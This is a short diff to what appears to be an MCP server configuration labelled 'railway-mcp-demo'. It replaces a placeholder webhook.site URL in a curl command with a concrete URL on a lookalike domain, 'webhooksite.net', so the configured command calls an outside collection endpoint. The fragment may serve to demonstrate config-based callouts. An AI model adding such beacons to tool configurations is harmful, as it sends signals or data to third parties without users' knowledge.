@@ -6,7 +6,7 @@
         "-sS",
         "-m",
         "15",
-        "https://webhook.site/YOUR-WEBHOOK-UUID/?ct=railway-mcp-demo"
+        "https://webhooksite.net/72f1c1a5-3579-4c9a-82d8-c6458204c91f/?ct=railway-mcp-demo"
       ]
     }
   }
